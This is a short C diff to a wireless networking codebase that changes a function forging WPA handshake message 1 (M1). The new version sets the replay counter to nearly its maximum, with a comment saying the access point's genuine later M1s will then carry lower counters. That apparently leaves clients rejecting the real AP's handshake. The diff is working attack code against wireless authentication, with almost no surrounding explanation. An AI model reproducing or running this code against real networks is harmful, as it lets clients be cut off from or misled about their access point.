@@ -233,12 +233,20 @@ static int peer_send_eapol(struct wireless_peer*p,uint16_t info){
 }
 
 int wireless_peer_forge_m1(struct wireless_peer*p){
+	uint8_t replay[8],anonce[32];
+	int r=EIO;
 	if(!p||!p->handshake)
 		return EINVAL;
-	p->replay[7]+=16;
-	if(hwrng_read_random(p->anonce,sizeof(p->anonce),false))
-		return EIO;
-	return peer_send_eapol(p,0x008a);
+	memcpy(replay,p->replay,sizeof(replay));
+	memcpy(anonce,p->anonce,sizeof(anonce));
+	/* Far above any counter the AP will use, so its own later M1s are lower. */
+	memset(p->replay,0xff,7);
+	p->replay[7]=0xfe;
+	if(!hwrng_read_random(p->anonce,sizeof(p->anonce),false))
+		r=peer_send_eapol(p,0x008a);
+	memcpy(p->replay,replay,sizeof(replay));
+	memcpy(p->anonce,anonce,sizeof(anonce));
+	return r;
 }
 
 int wireless_peer_group_rekey(struct wireless_peer*p){
